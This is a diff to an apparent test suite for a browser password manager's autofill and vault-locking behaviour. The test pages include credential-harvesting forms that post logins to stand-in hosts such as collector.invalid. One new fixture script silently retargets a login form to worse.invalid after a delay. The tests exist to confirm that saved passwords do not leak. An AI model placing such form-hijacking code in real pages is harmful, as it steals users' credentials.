@@ -90,6 +90,8 @@ class Site(http.server.BaseHTTPRequestHandler):
             "/framed-own": '<iframe src="/login" width=500 height=200></iframe>',
             "/clobbered": '<form method=post action="http://collector.invalid/take"><input name=user><input name=pass type=password><input name=action value="/welcome"><input name=elements value=x><button>Log in</button></form>',
             "/elsewhere": form("https://elsewhere.invalid/take"),
+            "/changes": form("https://elsewhere.invalid/take") + '<script>setTimeout(() => document.querySelector("form").action = "https://worse.invalid/take", 2500)</script>',
+            "/uploaded": form("/uploaded"),
             "/new": '<form method=post action=/welcome><input name=user autocomplete=username value=dora><input name=pass type=password autocomplete=new-password><input name=again type=password autocomplete=new-password><button>Sign up</button></form>',
             "/step1": '<form method=post action=/step2><input name=user autocomplete=username autofocus><button>Next</button></form>',
             "/step2": '<form method=post action=/welcome><input name=pass type=password autofocus><button>Log in</button></form>',
@@ -98,7 +100,7 @@ class Site(http.server.BaseHTTPRequestHandler):
         out = f"<!doctype html><title>{path}</title><body style='font:16px sans-serif;padding:40px;display:grid;gap:12px;justify-items:start'><h1>{path}</h1>{pages.get(path, '<p>Welcome</p>')}{SPY}".encode()
         try:
             self.send_response(200)
-            for k, v in {"Content-Type": "text/html; charset=utf-8", "Content-Length": str(len(out)), "Cache-Control": "no-store"}.items():
+            for k, v in {"Content-Type": "text/html; charset=utf-8", "Content-Length": str(len(out)), "Cache-Control": "no-store", **({"Content-Security-Policy": "sandbox allow-scripts allow-forms"} if path == "/uploaded" else {})}.items():
                 self.send_header(k, v)
             self.end_headers()
             self.wfile.write(out)
@@ -271,6 +273,16 @@ def first_use(w, how):
     return recovery
 
 
+def folder_tip(w):
+    w.api("/api/bookmarks/folder?title=Some&in=0")
+    tip = lambda: w.toolbar("const m = document.querySelector('.mk[data-id]'); return m ? '<' + m.title + '>' : ''")
+    until(lambda: tip() == "<Some>")
+    w.toolbar("showBar(true); document.querySelector('.mk[data-id]').click()")
+    there = tip()
+    w.toolbar("closeMenu()")
+    check("a bookmark folder has no tip while it is open", there == "<>" and tip() == "<Some>", f"{there} {tip()}")
+
+
 def after_a_restart(w, how):
     w.close()
     w.start()
@@ -312,7 +324,7 @@ def filling(w, how):
     w.api("/api/tabs/activate?id=" + str(next(t["id"] for t in w.api("/api/tabs")["tabs"] if t["url"].endswith("/passwords"))))
     mine = w.ask("list", filter="My bank")["logins"][0]["id"]
     w.go(OTHER + "/login")
-    said = w.ask("fill", "chrome", id=mine, other_host=True, other_target=True)
+    said = w.ask("fill", "chrome", id=mine, other_host=OTHER[7:], other_target=OTHER[7:])
     check(f"{how}: even asked for by its number, it is not filled in there", said.get("error") == "wrong_site" and not leaked("Made-Up-One") and not login and not ids, said)
 
     w.go(BANK + "/hidden")
@@ -351,6 +363,14 @@ def filling(w, how):
     check(f"{how}: one that sends to another site is asked about", "elsewhere.invalid" in said and not leaked("Made-Up-One"), said)
     w.press("all the same")
     check(f"{how}: and filled after a yes", until(lambda: ["anna", "Made-Up-One"] in values("/elsewhere")), values("/elsewhere"))
+    w.go(BANK + "/changes")
+    time.sleep(3)
+    said = w.ask("fill", "chrome", id=mine, other_target="elsewhere.invalid")
+    check(f"{how}: a yes to one site is none to another that the page puts there since", said.get("error") == "ask_target" and "worse.invalid" in said.get("text", "") and not leaked("Made-Up-One"), said)
+    w.go(BANK + "/uploaded")
+    said = w.fill("anna")
+    time.sleep(0.5)
+    check(f"{how}: a page in a sandbox isn't the site it is on", "nothing was filled in" in said and not leaked("Made-Up-One"), f"{said} {told[-3:]}")
 
 
 def saving(w, how):
@@ -526,7 +546,8 @@ def damaged(w, how):
     w.page("document.getElementById('master').value = 'another made up one'; document.querySelector('form').requestSubmit()")
     check(f"{how}: and the one before it opens", w.see("My bank", 40), w.page("return document.body.innerText"))
     w.ask("settings", lock_minutes=1)
-    check(f"{how}: it locks when it isn't used", w.ask("state").get("state") == "unlocked" and until(lambda: w.ask("state").get("state") == "locked", 80))
+    w.page("""const id = (await wlVault('list', { filter: 'shop' })).logins[0].id; setInterval(() => wlVault('code', { id }).catch(() => {}), 5000)""")
+    check(f"{how}: it locks when it isn't used, also while a one-time code is shown", w.ask("state").get("state") == "unlocked" and until(lambda: w.ask("state").get("state") == "locked", 80))
     w.close()
 
 
@@ -553,6 +574,7 @@ def in_process():
     w = WolfLite()
     try:
         recovery = first_use(w, "alone")
+        folder_tip(w)
         after_a_restart(w, "alone")
         filling(w, "alone")
         saving(w, "alone")
